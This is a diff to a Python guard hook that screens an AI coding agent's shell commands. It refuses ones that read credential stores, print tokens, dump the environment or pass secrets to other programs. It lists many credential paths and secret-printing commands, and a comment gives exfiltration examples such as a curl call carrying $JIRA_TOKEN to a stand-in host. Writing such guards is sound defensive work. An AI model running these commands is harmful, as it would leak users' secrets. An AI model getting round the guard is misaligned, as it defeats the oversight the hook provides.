@@ -113,6 +113,17 @@ class TooSlowToJudge(Exception):
     does not block, so the guard refuses instead of running on."""
 
 
+# When the guard must have answered by (time.monotonic()), set once per call: Claude Code's hook limit is 30 s and
+# a hook past it does not block, so a command too long to judge in time is refused (Book D131). None in tests.
+DEADLINE_SECONDS = 20
+DEADLINE: list[float | None] = [None]
+
+
+def check_deadline() -> None:
+    if DEADLINE[0] is not None and time.monotonic() > DEADLINE[0]:
+        raise TooSlowToJudge()
+
+
 _RULES: list[Rules] = []
 
 
@@ -223,9 +234,23 @@ def personal_home_path(text: str) -> bool:
 READ_TOOLS = frozenset({"Read", "Grep", "Glob", "NotebookRead"})
 # Pieces of a path or command that name a credential store wherever it sits.
 PRIVATE_MARKERS = (".git-credentials", "rclone.conf", ".netrc", ".credentials.json",
-                   "id_rsa", "id_ecdsa", "id_ed25519", "/.ssh/", "/.aws/", "/gcloud/", "/.docker/config.json")
+                   "id_rsa", "id_ecdsa", "id_ed25519", "/.ssh/", "/.aws/", "/gcloud/", "/.docker/config.json",
+                   # GitHub CLI, PostgreSQL, npm and Kubernetes tokens (Book D134).
+                   "/.config/gh/hosts.yml", "/gh/hosts.yml", ".pgpass", "pgpass.conf", "/.npmrc", "/.kube/config")
+# Files that hold a project's secrets by convention, named exactly (`.env.example` is a template, not one): Book D140.
+SECRET_FILE_NAMES = frozenset({".env", ".env.local", ".env.development", ".env.production", ".env.staging",
+                               ".env.development.local", ".env.production.local"})
+# Python code that reads the Book's credential tools' tokens or dumps the environment (Book D140): `import
+# bitbucket; bitbucket.token()`, `print(os.environ)`.
+PYTHON_CREDENTIAL_CODE = re.compile(
+    r"\b(?:import|from)\s+(?:bitbucket|jira|drive)\b|\b(?:token|credential)\s*\(|"
+    r"os\.environ\b(?!\s*(?:\[|\.get\s*\())|environ\.copy\(|"
+    r"(?:environ\[|environ\.get\(|getenv\()\s*['\"][^'\"]*(?:PASSWORD|PASSWD|TOKEN|SECRET|"
+    r"CREDENTIAL|API_?KEY|PRIVATE_?KEY)", re.IGNORECASE)
 SECRET_VARIABLE = re.compile(r"(PASSWORD|PASSWD|TOKEN|SECRET|CREDENTIAL|API_?KEY|PRIVATE_?KEY)", re.IGNORECASE)
 PRINTERS = frozenset({"echo", "printf", "write-output", "write-host", "print", "out-host", "out-string"})
+# Commands that only test a variable: `test -n "$TOKEN"` is how a session checks a secret is set.
+SECRET_CHECKERS = frozenset({"test", "[", "[["})
 # Builtins that print every exported variable with its value when given nothing else.
 ENVIRONMENT_PRINTERS = (["export"], ["export", "-p"], ["declare"], ["declare", "-p"], ["declare", "-x"],
                         ["typeset"], ["typeset", "-p"], ["typeset", "-x"])
@@ -288,7 +313,7 @@ def normal_path(text: str, cwd: str | None = None) -> str:
     if cwd is not None and not os.path.isabs(text):
         text = posixpath.join(str(cwd).replace("\\", "/"), text)
     trailing = text.endswith("/")
-    text = posixpath.normpath(text)
+    text = long_names(posixpath.normpath(text))
     if text.startswith("//"):
         text = text[1:]  # POSIX keeps a leading `//`; no path the guard compares means anything by it
     return (text + "/" if trailing and text != "/" else text).lower()
@@ -304,7 +329,9 @@ def private_places() -> list[tuple[str, bool]]:
             (f"{home}/.netrc", False), (f"{home}/.ssh", True), (f"{home}/.aws", True), (f"{home}/.config/gcloud", True),
             (f"{appdata}/gcloud", True), (f"{appdata}/rclone/rclone.conf", False),
             (f"{home}/.config/rclone/rclone.conf", False), (f"{home}/.docker/config.json", False),
-            (f"{home}/.claude/.credentials.json", False)]
+            (f"{home}/.claude/.credentials.json", False), (f"{home}/.config/gh", True), (f"{appdata}/GitHub CLI", True),
+            (f"{home}/.pgpass", False), (f"{appdata}/postgresql/pgpass.conf", False), (f"{home}/.npmrc", False),
+            (f"{home}/.kube", True)]
 
 
 def wildcard_segment(name: str, glob: str, dotglob: bool) -> bool:
@@ -341,7 +368,7 @@ def is_private(path_or_token: str, cwd: str | None = None, dotglob: bool = True)
         if any(could_name(text, place, folder, dotglob) for place, folder in private_places()):
             return True
     return text.startswith(posixpath.dirname(mine) + "/") or any(m in text for m in private_markers()) \
-        or bool(PROC_ENVIRON.search(text))
+        or bool(PROC_ENVIRON.search(text)) or posixpath.basename(text.rstrip("/")) in SECRET_FILE_NAMES
 
 
 def search_root(path: str, cwd: str | None = None) -> str:
@@ -677,6 +704,136 @@ def secret_copies(segments_: list[list[str]], powershell: bool) -> set[str]:
             return found
 
 
+# Password managers and tools that print a token they hold (Book D148, Book D153). `pass` with no command prints an
+# entry, so it is judged by the commands that print nothing; the rest by the commands that print.
+PASS_HARMLESS = frozenset({"ls", "list", "find", "search", "help", "version", "init", "git", "rm", "remove", "delete",
+                           "mv", "rename", "cp", "copy", "insert", "add", "--help", "--version"})
+
+
+@dataclass(frozen=True)
+class Printer:
+    """A tool's command that prints a credential: its words, after the tool's own options; and, when it prints only
+    with some, the short letters or long options that make it, or a word naming a token (`npm config get …_authToken`)."""
+    words: tuple[str, ...]
+    letters: str = ""
+    longs: frozenset[str] = frozenset()
+    token_named: bool = False
+
+    def prints(self, args: list[str], words: list[str], value_letters: str) -> bool:
+        """Whether this command, given `args` (`words`: their operands), prints the credential."""
+        if tuple(words[:len(self.words)]) != self.words:
+            return False
+        if self.token_named:
+            return any(re.search(r"token|_auth", word) for word in words[len(self.words):])
+        return not (self.letters or self.longs) or given(args, value_letters, self.letters, self.longs)
+
+
+@dataclass(frozen=True)
+class CredentialTool:
+    """A tool that holds credentials: its options that take a value (short letters, long names), wherever they stand,
+    and the commands that print one."""
+    letters: str = ""
+    longs: frozenset[str] = frozenset()
+    printers: tuple[Printer, ...] = ()
+
+
+CREDENTIAL_TOOLS = {
+    "gh": CredentialTool("hR", frozenset({"--hostname", "--repo", "--jq", "--template"}), (
+        Printer(("auth", "token")), Printer(("auth", "status"), "t", frozenset({"--show-token"})),
+        Printer(("config", "get"), token_named=True))),
+    "glab": CredentialTool("hR", frozenset({"--hostname", "--repo"}), (
+        Printer(("auth", "status"), "t", frozenset({"--show-token"})),)),
+    "security": CredentialTool("acCDGjlsrdpPt", printers=(
+        Printer(("find-generic-password",), "wg"), Printer(("find-internet-password",), "wg"),
+        Printer(("dump-keychain",)))),
+    "secret-tool": CredentialTool(printers=(Printer(("lookup",)), Printer(("search",)))),
+    "op": CredentialTool("", frozenset({"--account", "--config", "--encoding", "--session", "--format", "--vault",
+                                        "--fields", "--env-file", "--out-file", "--in-file"}), (
+        Printer(("read",)), Printer(("inject",)), Printer(("item", "get"), "", frozenset({"--reveal", "--otp"})),
+        Printer(("signin",), "", frozenset({"--raw"})), Printer(("run",), "", frozenset({"--no-masking"})))),
+    "aws": CredentialTool("", frozenset({"--profile", "--region", "--output", "--endpoint-url", "--query",
+                                         "--cli-read-timeout", "--cli-connect-timeout", "--ca-bundle", "--color",
+                                         "--cli-binary-format"}), (
+        Printer(("configure", "get")), Printer(("configure", "export-credentials")),
+        Printer(("sts", "get-session-token")), Printer(("sts", "assume-role")),
+        Printer(("ecr", "get-login-password")), Printer(("ecr-public", "get-login-password")))),
+    "gopass": CredentialTool(printers=(Printer(("show",)), Printer(("cat",)), Printer(("otp",)))),
+    "bw": CredentialTool("", frozenset({"--session"}), (Printer(("get",)),)),
+    "lpass": CredentialTool(printers=(Printer(("show",)),)),
+    "vault": CredentialTool(printers=(Printer(("kv", "get")), Printer(("read",)))),
+    "az": CredentialTool("o", frozenset({"--subscription", "--output", "--query"}), (
+        Printer(("keyvault", "secret", "show")),)),
+    "heroku": CredentialTool(printers=(Printer(("auth:token",)),)),
+    **{tool: CredentialTool("", frozenset({"--prefix", "--userconfig", "--globalconfig", "--location", "--registry",
+                                           "--workspace"}), (Printer(("config", "get"), token_named=True),))
+       for tool in ("npm", "pnpm", "yarn")},
+}
+# `kubectl get secret … -o yaml`: the output formats that print a secret's data.
+KUBECTL_OPTIONS_WITH_VALUE = frozenset({"--namespace", "--context", "--kubeconfig", "--cluster", "--user", "--selector",
+                                        "--output", "--server", "--token", "--field-selector"})
+KUBECTL_DATA_OUTPUT = re.compile(r"^(json|yaml|jsonpath|go-template|template|custom-columns)", re.IGNORECASE)
+
+
+def given(args: list[str], value_letters: str, letters: str, longs: Iterable[str]) -> bool:
+    """Whether `args` hold one of `letters` as a short flag — alone or run together (`-wa`), up to a letter that takes
+    a value (`-aw`: `w` is -a's value) — or one of `longs`, also as `--name=value` unless the value is false."""
+    for arg in args:
+        if arg == "--":
+            break
+        if arg.startswith("--"):
+            option, equals, value = arg.partition("=")
+            if option.lower() in longs and not (equals and value.lower() in FALSE_VALUES):
+                return True
+        elif arg.startswith("-") and len(arg) > 1:
+            for letter in arg[1:]:
+                if letter in letters:
+                    return True
+                if letter in value_letters:
+                    break
+    return False
+
+
+def operands(args: list[str], value_letters: str, value_longs: Iterable[str]) -> list[str]:
+    """`args` without their options and the options' values, up to `--`: `--profile dev configure get` is
+    `configure get`."""
+    found, skip = [], False
+    for arg in args:
+        if skip:
+            skip = False
+        elif arg == "--":
+            break
+        elif arg.startswith("--"):
+            skip = "=" not in arg and arg.lower() in value_longs
+        elif arg.startswith("-") and len(arg) > 1:
+            at = next((position for position, letter in enumerate(arg[1:]) if letter in value_letters), None)
+            skip = at == len(arg) - 2  # the value is the next word only when the letter ends the word
+        else:
+            found.append(arg.lower())
+    return found
+
+
+def credential_tool_reads(name: str, args: list[str]) -> bool:
+    """Whether `name args...` prints a credential a tool holds (CREDENTIAL_TOOLS, `pass`, `kubectl get secret -o yaml`,
+    a Docker credential helper's `get`), past the tool's own options wherever they stand."""
+    if name == "pass":
+        return not args or args[0].lower() not in PASS_HARMLESS
+    if name.startswith("docker-credential-"):
+        return operands(args, "", ())[:1] == ["get"]
+    if name == "kubectl":
+        words = operands(args, "nlos", KUBECTL_OPTIONS_WITH_VALUE)
+        formats = [value for index, arg in enumerate(args) for value in (
+            [args[index + 1]] if arg in ("-o", "--output") and index + 1 < len(args) else
+            [arg.split("=", 1)[1]] if arg.startswith(("-o=", "--output=")) else
+            [arg[2:]] if arg.startswith("-o") and len(arg) > 2 else [])]
+        return words[:1] == ["get"] and len(words) > 1 and words[1].startswith("secret") \
+            and any(KUBECTL_DATA_OUTPUT.match(value) for value in formats)
+    tool = CREDENTIAL_TOOLS.get(name)
+    if tool is None:
+        return False
+    words = operands(args, tool.letters, tool.longs)
+    return any(printer.prints(args, words, tool.letters) for printer in tool.printers)
+
+
 def private_shell_findings(argv: list[str], segment: list[str], cwd: str | None = None, powershell: bool = False,
                            secret_names: Iterable[str] = ()) -> list[Finding]:
     """Commands that would read or print a credential: the stores themselves, and the tools that dump them."""
@@ -688,10 +845,22 @@ def private_shell_findings(argv: list[str], segment: list[str], cwd: str | None 
         return [private_finding("This command names")]
     if any(search_reaches_store(root, cwd) for root in recursive_search_roots(name, args)):
         return [private_finding(STORE_SEARCH)]
-    if (name == "rclone" and lowered[:1] == ["config"] and len(lowered) > 1 and lowered[1] in ("show", "dump")) \
-            or (name == "git" and "credential" in lowered[:2]) \
+    # Python given code on the command line that reads a credential tool's token or dumps the environment (Book D140).
+    if PYTHONS.match(name):
+        code = " ".join(args[index + 1] for index, arg in enumerate(args[:-1]) if arg == "-c")
+        code += " ".join(arg[2:] for arg in args if arg.startswith("-c") and len(arg) > 2)
+        if code and PYTHON_CREDENTIAL_CODE.search(code):
+            return [private_finding("This code reads")]
+    git_sub = lowered[git_subcommand(args)] if name == "git" and git_subcommand(args) < len(args) else ""
+    if (name == "rclone" and lowered[:1] == ["config"] and len(lowered) > 1 and lowered[1] in ("show", "dump", "file")) \
+            or (name == "git" and ("credential" in lowered[:2] or git_sub == "credential"
+                                   or git_sub.startswith("credential-"))) \
+            or (name.startswith("git-credential")) \
+            or (name == "gh" and lowered[:2] == ["auth", "token"]) \
+            or (name in ("declare", "typeset", "export", "readonly") and "-p" in lowered
+                and any(SECRET_VARIABLE.search(arg) for arg in args if not arg.startswith("-"))) \
             or (name == "gcloud" and "auth" in lowered and any(a.startswith("print-") for a in lowered)) \
-            or (name == "az" and "get-access-token" in lowered) \
+            or (name == "az" and "get-access-token" in lowered) or credential_tool_reads(name, args) \
             or name == "printenv" or segment == ["env"] or segment == ["set"] or segment in ENVIRONMENT_PRINTERS \
             or (name in ("get-childitem", "gci", "dir", "ls") and any(a.rstrip("/\\").lower() == "env:" for a in args)):
         return [private_finding("This command prints")]
@@ -709,6 +878,15 @@ def private_shell_findings(argv: list[str], segment: list[str], cwd: str | None 
         return [Finding("private-settings", DENY,
                         "This prints a variable that holds a secret. Check that it is set (`test -n \"$VAR\"`) — "
                         "never print it (CLAUDE.md, Private settings).", None)]
+    # Handed to any other program (`curl "https://x/?t=$JIRA_TOKEN"`, `nslookup $TOKEN.x`), a secret can leave the
+    # machine (Book D128); a session reaches a service through the tool that holds the credential instead.
+    assigns = bool(argv) and bool(ASSIGNMENT.match(argv[0]) or argv[1:2] == ["="]
+                                  or re.match(r"^\$[A-Za-z_]\w*=", argv[0]))
+    if name not in SECRET_CHECKERS and not assigns and any(secret_reference.search(token) for token in args):
+        return [Finding("private-settings", DENY,
+                        "This hands a variable that holds a secret to a program, which could send it anywhere. A "
+                        "session reaches a service through the tool that holds the credential (`book pr`, "
+                        "`book jira`), never with it (CLAUDE.md, Private settings).", None)]
     return []
 
 
@@ -743,29 +921,70 @@ REDIRECTS = frozenset({">", ">>", ">|", "&>", "&>>"})
 @dataclass(frozen=True)
 class Wrapper:
     """A command that runs the command after it: its own options that take a value (short letters, long
-    names), how many words it takes before the command, and the options that change the folder it runs in."""
+    names), how many words it takes before the command, and the options that change the folder it runs in.
+    Some run a command only in one form (`sub`: `op run`, `uv run`); some take it after `--` when there is one
+    (`dashes`); some take a command line as an option's value (`commands`: `su -c`, `flock f -c`), judged as
+    `sh -c`, and run nothing else (`runs_rest` False: `su user`); `joins` runs the rest as one command line
+    (`watch`); `output` names the options that write a file (`time -o`, `strace -o`)."""
     short: str = ""
     long: frozenset[str] = frozenset()
     words: int = 0
     chdir: frozenset[str] = frozenset()
+    sub: str = ""
+    dashes: bool = False
+    commands: frozenset[str] = frozenset()
+    runs_rest: bool = True
+    joins: bool = False
+    output: frozenset[str] = frozenset()
 
 
 # Each wrapper's own options are skipped, with their values, before the command is chosen:
-# `env -u X git push …` runs git, not `-u`.
+# `env -u X git push …` runs git, not `-u`. What a wrapper runs is judged as typed (Book D154).
 WRAPPERS = {
     "env": Wrapper("uCSP", frozenset({"--unset", "--chdir", "--split-string"}), chdir=frozenset({"-C", "--chdir"})),
     "sudo": Wrapper("ughpCDrtUTR", frozenset({"--user", "--group", "--host", "--prompt", "--close-from", "--chdir",
                                               "--role", "--type", "--other-user", "--command-timeout", "--chroot"}),
                     chdir=frozenset({"-D", "--chdir"})),
     "doas": Wrapper("uC"),
-    "time": Wrapper("fo", frozenset({"--format", "--output"})),
+    "time": Wrapper("fo", frozenset({"--format", "--output"}), output=frozenset({"-o", "--output"})),
     "timeout": Wrapper("ks", frozenset({"--kill-after", "--signal"}), words=1),
     "nice": Wrapper("n", frozenset({"--adjustment"})),
     "ionice": Wrapper("cnpPu", frozenset({"--class", "--classdata", "--pid", "--pgid", "--uid"})),
     "stdbuf": Wrapper("ioe", frozenset({"--input", "--output", "--error"})),
     "exec": Wrapper("a"),
     "nohup": Wrapper(), "setsid": Wrapper(), "command": Wrapper(), "builtin": Wrapper(),
-    "rtk": Wrapper(), "proxy": Wrapper(),
+    "rtk": Wrapper(), "proxy": Wrapper(), "chronic": Wrapper(), "unbuffer": Wrapper(), "busybox": Wrapper(),
+    # `wsl git push ...` runs git in the Linux side on the same files (Book D130).
+    "wsl": Wrapper("ude", frozenset({"--user", "--distribution", "--exec", "--cd"}), chdir=frozenset({"--cd"})),
+    "flock": Wrapper("wE", frozenset({"--timeout", "--wait", "--conflict-exit-code"}), words=1,
+                     commands=frozenset({"-c", "--command"})),
+    "taskset": Wrapper(words=1),  # the CPU mask, also after `-c`
+    "caffeinate": Wrapper("tw"),
+    "strace": Wrapper("eopsuEabIOPSX", frozenset({"--output", "--trace", "--attach", "--user", "--env", "--signal",
+                                                  "--string-limit", "--status"}), output=frozenset({"-o", "--output"})),
+    "runuser": Wrapper("ugGsw", frozenset({"--user", "--group", "--supp-group", "--shell", "--whitelist-environment"}),
+                       dashes=True, commands=frozenset({"-c", "--command", "--session-command"}), runs_rest=False),
+    "su": Wrapper("cgGsw", frozenset({"--command", "--session-command", "--group", "--supp-group", "--shell",
+                                      "--whitelist-environment"}),
+                  commands=frozenset({"-c", "--command", "--session-command"}), runs_rest=False),
+    "script": Wrapper("cEIOBT", frozenset({"--command", "--echo", "--log-in", "--log-out", "--log-io", "--log-timing",
+                                           "--logging-format", "--output-limit"}),
+                      commands=frozenset({"-c", "--command"}), runs_rest=False),
+    "nix-shell": Wrapper("pIA", frozenset({"--run", "--command", "--packages", "--attr", "--include"}),
+                         commands=frozenset({"--run", "--command"}), runs_rest=False),
+    "watch": Wrapper("n", frozenset({"--interval"}), joins=True),  # runs its words as one line, through `sh -c`
+    "op": Wrapper("", frozenset({"--env-file", "--account", "--config", "--encoding", "--session"}), sub="run",
+                  dashes=True),
+    "aws-vault": Wrapper("dt", frozenset({"--duration", "--mfa-token", "--region", "--backend", "--keychain",
+                                          "--prompt"}), words=1, sub="exec", dashes=True),
+    "doppler": Wrapper("pc", frozenset({"--project", "--config", "--token", "--fallback", "--mount", "--scope",
+                                        "--name-transformer", "--api-host"}), sub="run", dashes=True,
+                       commands=frozenset({"--command"})),
+    "dotenv": Wrapper("evc", frozenset({"--file"}), dashes=True),
+    "uv": Wrapper("pw", frozenset({"--with", "--with-editable", "--with-requirements", "--python", "--package",
+                                   "--env-file", "--directory", "--project", "--extra", "--group", "--index"}),
+                  sub="run"),
+    "poetry": Wrapper("CP", frozenset({"--directory", "--project"}), sub="run"),
 }
 
 # Tools that write every path they are given, and those that write only their destination.
@@ -778,6 +997,43 @@ WRITES_ALL_ARGS = frozenset({
     "out-file", "rename-item", "ri", "mi", "ni", "sc", "ac", "del", "erase", "rd", "rmdir",
 })
 WRITES_DESTINATION = frozenset({"cp", "copy-item", "cpi", "copy", "install", "rsync", "ln"})
+# Tools that write the file an option names, and editors, which write every file they open (Book D134).
+OUTPUT_FLAG_WRITERS = {"sort": ("-o", "--output"), "shuf": ("-o", "--output")}
+EDITORS = frozenset({"vim", "vi", "nvim", "nano", "emacs", "ed", "ex", "pico", "micro"})
+
+
+def link_path(name: str, args: list[str]) -> str | None:
+    """The link a command makes: `ln -s <to> <link>`, `mklink [/d|/j] <link> <to>`, `New-Item -ItemType
+    SymbolicLink|Junction|HardLink -Path <link>`; None when it makes none."""
+    lowered = [arg.lower() for arg in args]
+    positional = [arg for arg in args if not arg.startswith(("-", "/"))]
+    symbolic = "--symbolic" in lowered or any(
+        arg.startswith("-") and not arg.startswith("--") and "s" in arg[1:] for arg in lowered)
+    if name == "ln" and symbolic:
+        paths = [arg for arg in args if not arg.startswith("-")]
+        return paths[-1] if len(paths) >= 2 else None
+    if name == "mklink":
+        return positional[0] if positional else None
+    if name in ("new-item", "ni") and any(kind in lowered for kind in ("symboliclink", "junction", "hardlink")):
+        for index, arg in enumerate(lowered[:-1]):
+            if arg in ("-path", "-p"):
+                return args[index + 1]
+        return positional[0] if positional else None
+    return None
+
+
+def option_values(args: list[str], flags: tuple[str, ...]) -> list[str]:
+    """The values `args` give each of `flags`: `-o f`, `-of` and `--output=f` forms."""
+    found = []
+    for index, arg in enumerate(args):
+        for flag in flags:
+            if arg == flag and index + 1 < len(args):
+                found.append(args[index + 1])
+            elif flag.startswith("--") and arg.startswith(flag + "="):
+                found.append(arg[len(flag) + 1:])
+            elif not flag.startswith("--") and arg.startswith(flag) and len(arg) > len(flag):
+                found.append(arg[len(flag):])
+    return found
 # Of those, the ones that remove or move a folder whole, everything under it with it.
 WHOLE_FOLDER_WRITERS = frozenset({
     "rm", "mv", "shred", "unlink", "remove-item", "move-item", "rename-item", "ri", "mi", "del", "erase", "rd", "rmdir",
@@ -828,8 +1084,26 @@ class Repo:
             raise GitUnavailable(f"git did not answer ({type(error).__name__})") from error
         return done.stdout.strip() if done.returncode == 0 else None
 
+    def stash_files(self, ref: str) -> list[str] | None:
+        """The files a stash would write back, or None when git cannot say."""
+        try:
+            listed = self._git("stash", "show", "--include-untracked", "--name-only", ref)
+            if listed is None:
+                listed = self._git("stash", "show", "--name-only", ref)
+        except GitUnavailable:
+            return None
+        return None if listed is None else [line for line in listed.splitlines() if line.strip()]
+
+    def git_alias(self, name: str, cwd: str | None = None) -> str | None:
+        """What `git <name>` expands to when the person's git config makes it an alias, else None (Book D140)."""
+        return self._git("config", "--get", f"alias.{name}", cwd=cwd)
+
     def exists(self, rel: str) -> bool:
         return os.path.exists(os.path.join(self.root, rel))
+
+    def tracked(self, rel: str) -> bool:
+        """Whether git tracks `rel` (committed or staged): a file it does not is no snapshot."""
+        return self._git("ls-files", "--error-unmatch", "--", rel) is not None
 
     def is_folder(self, rel: str) -> bool:
         return os.path.isdir(os.path.join(self.root, rel))
@@ -964,6 +1238,8 @@ class Repo:
         """
         if cwd is None or not self.knows(cwd):
             return None
+        if same_folder(cwd, self.root):
+            return None  # the project's own top folder: two git starts saved on every push and commit
         theirs = self._git("rev-parse", "--path-format=absolute", "--git-common-dir", cwd=cwd)
         ours = self._git("rev-parse", "--path-format=absolute", "--git-common-dir")
         if not theirs or not ours or same_folder(theirs, ours):
@@ -997,8 +1273,28 @@ def same_folder(one: str, other: str) -> bool:
 
 # ---------------------------------------------------------------- paths
 
+# `\\?\C:\x` and `\\.\C:\x` name C:\x; `\\?\UNC\host\share` names \\host\share (Book D126).
+DEVICE_PREFIX = re.compile(r"^[\\/]{2}[?.][\\/](UNC[\\/])?", re.IGNORECASE)
+# An 8.3 short name's tilde: `BOILER~1`, `PROGRA~2`.
+SHORT_NAME = re.compile(r"~\d")
+
+
+def long_names(path: str) -> str:
+    """An absolute Windows path with its 8.3 short names written out (`~/BOILER~1/local.toml` named the private
+    settings file unseen, Book D126): the folders that exist are resolved, the rest kept. Elsewhere, unchanged."""
+    if os.name != "nt" or not SHORT_NAME.search(path) or not os.path.isabs(path):
+        return path
+    try:
+        return os.path.realpath(path).replace("\\", "/")
+    except (OSError, ValueError):
+        return path
+
+
 def to_native(path: str) -> str:
-    """Git Bash writes D:\\x as /d/x; turn it back so relpath can compare it."""
+    """Git Bash writes D:\\x as /d/x; turn it back so relpath can compare it. A device prefix is dropped."""
+    prefix = DEVICE_PREFIX.match(path)
+    if prefix:
+        path = ("//" if prefix.group(1) else "") + path[prefix.end():]
     if os.name == "nt":
         match = re.match(r"^/([a-zA-Z])(/|$)(.*)", path)
         if match:
@@ -1134,6 +1430,20 @@ def whole_target(target: str, cwd: str, root: str, pathspec: bool = False) -> st
     return (pattern if rel == "." else f"{rel}/{pattern}") if pattern else rel
 
 
+def taken_whole(rel: str, repo: Repo, r: "Rules") -> bool:
+    """
+    A single file under a read-only folder that a move or delete may take whole: a maintained file
+    (/book:check-sources moves a tracker's current copy into its `backup/` before the new one lands, and
+    check-protected-paths still fails a maintained file left deleted), or a file git does not track — a stray,
+    never a snapshot. A folder, a glob or a committed snapshot is never taken.
+    """
+    if rel in ("", ".") or any(char in rel for char in "*?[") or repo.is_folder(rel):
+        return False
+    if matches(rel, r.read_only_maintained):
+        return True
+    return repo.exists(rel) and not repo.tracked(rel)
+
+
 def path_findings(rel: str, repo: Repo, whole_folder: bool = False) -> list[Finding]:
     """
     The repository's own rules for one path. `whole_folder`: the command removes, moves or restores the
@@ -1150,7 +1460,9 @@ def path_findings(rel: str, repo: Repo, whole_folder: bool = False) -> list[Find
     if not whole_folder and any(char in rel for char in "*?["):
         return glob_findings(rel, repo)
 
-    if (matches(rel, r.read_only) and not matches(rel, r.read_only_maintained) and repo.exists(rel)) or under(r.read_only):
+    if not (whole_folder and taken_whole(rel, repo, r)) and (
+            (matches(rel, r.read_only) and not matches(rel, r.read_only_maintained) and repo.exists(rel))
+            or under(r.read_only)):
         return [Finding("read-only", DENY, f"{rel} {r.read_only_reason}", rel)]
     if matches(rel, r.never_by_hand) or under(r.never_by_hand):
         return [Finding("never-by-hand", DENY, f"{rel} {r.never_by_hand_reason}", rel)]
@@ -1291,7 +1603,7 @@ GIT_CONFIG_FILE = re.compile(r"(^|/)(\.git/(config|config\.worktree|worktrees/[^
 def absolute_path(target: str, cwd: str) -> str:
     """`target` as an absolute path with forward slashes: `~`, `$HOME` and their kin expanded, `..` resolved."""
     text = to_native(expand_home(target.strip().strip("'\""))).replace("\\", "/")
-    return posixpath.normpath(text if os.path.isabs(text) else posixpath.join(cwd.replace("\\", "/"), text))
+    return long_names(posixpath.normpath(text if os.path.isabs(text) else posixpath.join(cwd.replace("\\", "/"), text)))
 
 
 GATE_MARKER = re.compile(r"(^|/)\.git/(worktrees/[^/]+/)?(factory-review-verdict|factory-local-ci)$", re.IGNORECASE)
@@ -1318,6 +1630,9 @@ def git_config_file_findings(target: str, cwd: str) -> list[Finding]:
 # confirms every change. Inside the repository, `[guard] ask` covers .claude/settings*.json.
 CLAUDE_SETTINGS = frozenset({"settings.json", "settings.local.json"})
 CLAUDE_STATE = frozenset({".claude.json", "managed-settings.json"})
+# What in the config folder steers every later session: its instructions, hooks, skills, agents, commands and
+# plugins (Book D127). Its projects/ folder (memory, transcripts) is the session's own to write.
+CLAUDE_STEERING = frozenset({"claude.md", "hooks", "skills", "agents", "commands", "plugins", "output-styles"})
 CLAUDE_CONFIG_DIR_FORMS = ("$env:CLAUDE_CONFIG_DIR", "%CLAUDE_CONFIG_DIR%", "${CLAUDE_CONFIG_DIR}", "$CLAUDE_CONFIG_DIR")
 
 
@@ -1349,6 +1664,9 @@ def is_claude_settings(target: str, cwd: str, folder_too: bool = False) -> bool:
     config_dir = posixpath.normpath(to_native(configured).replace("\\", "/")).lower() if configured else ""
     if folder_too and ((name.startswith(".claude") and not name.endswith(".json")) or absolute == config_dir):
         return True
+    for top in {config_dir, normal_path("~/.claude").rstrip("/")} - {""}:
+        if absolute.startswith(top + "/") and absolute[len(top) + 1:].split("/", 1)[0] in CLAUDE_STEERING:
+            return True
     return name in CLAUDE_SETTINGS and (posixpath.basename(folder).startswith(".claude") or folder == config_dir)
 
 
@@ -2053,6 +2371,7 @@ class Unwrapped:
     xargs_replace: str | None = None  # the replace string itself: `{}`, or what `-I`, `-i` or `--replace=` names
     prints_environment: bool = False  # `env [options]` alone
     findings: list[Finding] | None = None
+    runner: list[str] | None = None  # `uv run …`, `op run …` whole: judged as itself too, not only what it runs
 
 
 def unwrap(plain: list[str], raw: list[str], cwd: str, repo: Repo, powershell: bool) -> Unwrapped:
@@ -2069,43 +2388,65 @@ def unwrap(plain: list[str], raw: list[str], cwd: str, repo: Repo, powershell: b
             continue
         if name in WRAPPERS and not (powershell and name == "time"):
             spec = WRAPPERS[name]
+            start = index
             index += 1
-            while index < len(plain) and plain[index].startswith("-") and plain[index] != "-":
-                option = plain[index]
-                if option == "--":
-                    index += 1
+            if spec.sub:
+                if index >= len(plain) or plain[index].lower() != spec.sub:
+                    index = start  # `op item list`, `uv pip …`: not the form that runs a command
                     break
-                long_name, _, attached = option.partition("=") if option.startswith("--") else (option, "", "")
-                letter = next((c for c in option[1:] if c in spec.short), "") if not option.startswith("--") else ""
-                takes_value = long_name in spec.long or bool(letter)
-                if option.startswith("--") and not attached and takes_value:
-                    value_at = index + 1
-                elif letter and option.endswith(letter):
-                    value_at = index + 1
-                else:
-                    value_at = None
-                value = plain[value_at] if value_at is not None and value_at < len(plain) else (
-                    attached or (option[option.index(letter) + 1:] if letter else ""))
-                raw_value = raw[value_at] if value_at is not None and value_at < len(raw) else value
-                if name == "env" and (letter == "S" or long_name == "--split-string"):
-                    if "$" in raw_value or SUBSTITUTION_WORD.search(raw_value):
-                        result.findings.append(hidden("`env -S` splits text built when it runs."))
+                index += 1
+            if name in RUNNERS or name in CREDENTIAL_TOOLS:
+                result.runner = plain[start:]  # `uv run` and `op run` are judged themselves too
+            dashes = plain.index("--", index) if spec.dashes and "--" in plain[index:] else None
+            if dashes is not None or not spec.runs_rest:
+                # `op run … -- cmd`: the command follows `--`. `su user -c '…'`: only a `-c` runs one.
+                end = dashes if dashes is not None else len(plain)
+                at = index
+                while at < end:
+                    option = wrapper_option(spec, plain, raw, at)
+                    if option.command is not None:
+                        result.argv, result.raw = ["sh", "-c", option.value], ["sh", "-c", option.raw_value]
                         return result
-                    try:
-                        words = shlex.split(unmark(value))
-                    except ValueError:
-                        result.findings.append(hidden("`env -S` holds words the guard cannot split."))
+                    at = option.next
+                if dashes is None:
+                    index = start
+                    break
+                index = dashes + 1
+                continue
+            for _ in range(2 if spec.words else 1):  # `flock <file> -c …`: options after the words too
+                while index < len(plain) and plain[index].startswith("-") and plain[index] != "-":
+                    if plain[index] == "--":
+                        index += 1
+                        break
+                    option = wrapper_option(spec, plain, raw, index)
+                    if option.command is not None:
+                        result.argv, result.raw = ["sh", "-c", option.value], ["sh", "-c", option.raw_value]
                         return result
-                    after = (value_at + 1) if value_at is not None else index + 1
-                    plain = plain[:index] + words + plain[after:]
-                    raw = raw[:index] + words + raw[after:]
-                    continue
-                if (long_name in spec.chdir or ("-" + letter) in spec.chdir) and takes_value:
-                    result.cwd = change_dir(result.cwd, value, repo)
-                if name == "time" and (letter == "o" or long_name == "--output") and takes_value:
-                    result.findings.extend(write_path_findings(value, result.cwd, repo))
-                index = (value_at + 1) if value_at is not None else index + 1
-            index += spec.words
+                    if name == "env" and (option.letter == "S" or option.long_name == "--split-string"):
+                        if "$" in option.raw_value or SUBSTITUTION_WORD.search(option.raw_value):
